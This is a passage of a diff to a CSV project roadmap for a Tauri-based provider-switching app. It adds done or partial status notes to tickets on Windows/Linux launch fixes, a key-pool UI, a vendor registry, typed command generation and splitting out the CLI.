 **Problem.** User crash reports cannot be symbolicated. Recoverable task panics look like crashes. crash.log grows without limit. Rust-based child CLIs such as Codex start printing backtraces.
 
@@ -3754,11 +3944,13 @@ Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · ups
 
 Sources: X4-12 (finder-reported), X4-13 (finder-reported), B8-22 (verified:partially), X3-11 (finder-reported)
 "
-CCS-096,"Windows/Linux launch fixes: .bat quoting, AppImage autostart, env-conflict deletes",fix,"Platform, performance and developer experience",M3,P2,medium,M,main+pr1,present,CCS-004,"fix,p2,m3,windows,linux,platform",X4-05 X4-16 X4-14 X4-15 B8-10,"### CCS-096 — Windows/Linux launch fixes: .bat quoting, AppImage autostart, env-conflict deletes
+CCS-096,"Windows/Linux launch fixes: .bat quoting, AppImage autostart, env-conflict deletes",fix,"Platform, performance and developer experience",M3,P2,medium,M,main+pr1,present,done,Done in B11 (cbb1913cb).,CCS-004,"fix,p2,m3,windows,linux,platform",X4-05 X4-16 X4-14 X4-15 B8-10,"### CCS-096 — Windows/Linux launch fixes: .bat quoting, AppImage autostart, env-conflict deletes
 
 `fix` · **P2** · M3 · track H (Platform, performance and developer experience) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B11 (cbb1913cb).
 
 **Problem.** 'Open terminal' in a project directory whose path contains & ( ) or CJK characters fails with 'The system cannot find the path specified' and exits the batch. If the Windows profile or temp path contains such characters, --settings points to a non-existent file, so claude starts without the provider config. This is likely for the app's Chinese-speaking users.
 
@@ -3798,11 +3990,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: X4-05 (spot-checked:confirmed), X4-16 (finder-reported), X4-14 (finder-reported), X4-15 (finder-reported), B8-10 (verified:partially)
 "
-CCS-097,Ship routing and key-pool UI with per-key status; make rotation work for Grok Build,improve,Proxy correctness,M3,P3,medium,L,pr1-new-code,present,CCS-004,"improve,p3,m3,proxy,ui",P2-12 P2-17 P2-16,"### CCS-097 — Ship routing and key-pool UI with per-key status; make rotation work for Grok Build
+CCS-097,Ship routing and key-pool UI with per-key status; make rotation work for Grok Build,improve,Proxy correctness,M3,P3,medium,L,pr1-new-code,present,done,Done in B28 (d2dc65bdc). P2-17 per-key cooldown UI and key attribution carried forward.,CCS-004,"improve,p3,m3,proxy,ui",P2-12 P2-17 P2-16,"### CCS-097 — Ship routing and key-pool UI with per-key status; make rotation work for Grok Build
 
 `improve` · **P3** · M3 · track D (Proxy correctness) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B28 (d2dc65bdc). P2-17 per-key cooldown UI and key attribution carried forward.
 
 **Problem.** PRODUCT-13 is reported DONE, but users can't create a model rule or choose least-latency or cheapest. Users who set strategy, sticky sessions or weights with failover off see no effect and no explanation.
 
@@ -3839,11 +4033,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P2-12 (verified:partially), P2-17 (verified:confirmed), P2-16 (verified:confirmed) · previous roadmap: PRODUCT-13, PRODUCT-32, PROXY-19
 "
-CCS-098,Introduce a single vendor registry that generates per-app presets with stable ids,refactor,"Frontend correctness, a11y and i18n",M3,P3,high,XL,main+pr1,present,CCS-004 CCS-087,"refactor,p3,m3,presets,refactor",F5-17 F5-16 P5-16 F5-18,"### CCS-098 — Introduce a single vendor registry that generates per-app presets with stable ids
+CCS-098,Introduce a single vendor registry that generates per-app presets with stable ids,refactor,"Frontend correctness, a11y and i18n",M3,P3,high,XL,main+pr1,present,partial,"First increment: vendor registry (src/config/vendors) for PackyCode, AIGoCode and Cubence with per-app snapshots (B28). Remaining: move the other shared vendors, per-vendor model lists and protocol facts, single-source model ids, vendor hosts out of src-tauri, promotion expiry dates.",CCS-004 CCS-087,"refactor,p3,m3,presets,refactor",F5-17 F5-16 P5-16 F5-18,"### CCS-098 — Introduce a single vendor registry that generates per-app presets with stable ids
 
 `refactor` · **P3** · M3 · track G (Frontend correctness, a11y and i18n) · severity high · effort XL · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004, CCS-087
+
+Ticket status (2026-12-16): **partial**. First increment: vendor registry (src/config/vendors) for PackyCode, AIGoCode and Cubence with per-app snapshots (B28). Remaining: move the other shared vendors, per-vendor model lists and protocol facts, single-source model ids, vendor hosts out of src-tauri, promotion expiry dates.
 
 **Problem.** Each vendor change costs up to 7 manual edits. Per-client URL and auth rules are rederived by hand every time, which is the root cause of most correctness findings in this area. Reviewers cannot see whether all apps were updated.
 
@@ -3881,11 +4077,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: F5-17 (spot-checked:confirmed), F5-16 (finder-reported), P5-16 (finder-reported), F5-18 (finder-reported)
 "
-CCS-099,"Generate the invoke handler from tauri-specta and remove unused commands, wrappers and dead code",refactor,"Platform, performance and developer experience",M3,P3,medium,L,pr1-new-code,present,CCS-004,"refactor,p3,m3,dx,cleanup",P6-08 P6-09 B8-21 F2-20 B9-15 B2-22 B3-22 B1-18 F4-20,"### CCS-099 — Generate the invoke handler from tauri-specta and remove unused commands, wrappers and dead code
+CCS-099,"Generate the invoke handler from tauri-specta and remove unused commands, wrappers and dead code",refactor,"Platform, performance and developer experience",M3,P3,medium,L,pr1-new-code,present,partial,"First increment: specta-typed commands with an allowlist ratchet for untyped ones (B25). Remaining: type the 182 allowlisted commands, replace generate_handler!, remove or wire 26 uncalled commands; maintainer dismisses two CodeQL false positives on the command lists.",CCS-004,"refactor,p3,m3,dx,cleanup",P6-08 P6-09 B8-21 F2-20 B9-15 B2-22 B3-22 B1-18 F4-20,"### CCS-099 — Generate the invoke handler from tauri-specta and remove unused commands, wrappers and dead code
 
 `refactor` · **P3** · M3 · track H (Platform, performance and developer experience) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. First increment: specta-typed commands with an allowlist ratchet for untyped ones (B25). Remaining: type the 182 allowlisted commands, replace generate_handler!, remove or wire 26 uncalled commands; maintainer dismisses two CodeQL false positives on the command lists.
 
 **Problem.** Every new command must be added to two Rust lists and, if untyped, to a hand-written TS wrapper. Drift between the TS wrapper and the Rust signature is only caught at runtime. Porting upstream's ~20 new commands (Pi, xAI OAuth, models.dev, ...) will add more untyped commands unless the registry changes first.
 
@@ -3929,11 +4127,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P6-08 (spot-checked:confirmed), P6-09 (finder-reported), B8-21 (verified:partially), F2-20 (verified:confirmed), B9-15 (verified:partially), B2-22 (verified:confirmed), B3-22 (verified:confirmed), B1-18 (verified:confirmed), F4-20 (verified:confirmed) · previous roadmap: CFG-31, CMD-02, CMD-20, CMD-47, DB-37, FE-ARCH-13, FE-UI-05, PRODUCT-60, PROV-22, PROXY-22, PROXY-28, SVC-32, SVC-51
 "
-CCS-100,Decouple the ccs CLI from Tauri/WebKit as the first step of the crate split,improve,"Platform, performance and developer experience",M3,P3,medium,XL,pr1-new-code,present,CCS-004 CCS-099,"improve,p3,m3,cli,architecture",P6-11 P6-04,"### CCS-100 — Decouple the ccs CLI from Tauri/WebKit as the first step of the crate split
+CCS-100,Decouple the ccs CLI from Tauri/WebKit as the first step of the crate split,improve,"Platform, performance and developer experience",M3,P3,medium,XL,pr1-new-code,present,partial,"Quick win and first decoupling step: ccs shipped and checked in release artifacts, CLI guarded against commands/tauri (B29, review fixes). Remaining: cc-switch-core crate without tauri, ccs writes delegated to the running app, ccs on PATH on macOS/Windows, full CLI tests against the release binary.",CCS-004 CCS-099,"improve,p3,m3,cli,architecture",P6-11 P6-04,"### CCS-100 — Decouple the ccs CLI from Tauri/WebKit as the first step of the crate split
 
 `improve` · **P3** · M3 · track H (Platform, performance and developer experience) · severity medium · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004, CCS-099
+
+Ticket status (2026-12-16): **partial**. Quick win and first decoupling step: ccs shipped and checked in release artifacts, CLI guarded against commands/tauri (B29, review fixes). Remaining: cc-switch-core crate without tauri, ccs writes delegated to the running app, ccs on PATH on macOS/Windows, full CLI tests against the release binary.
 
 **Problem.** On a headless Linux server, a ccs built from this crate needs libwebkit2gtk-4.1, gtk3 and similar shared libraries just to print `ccs list`. Users of the desktop app get no ccs at all, so PRODUCT-10/11 reach almost no one. The binary is also another 100+ MB link of the full crate on every CI build.
 
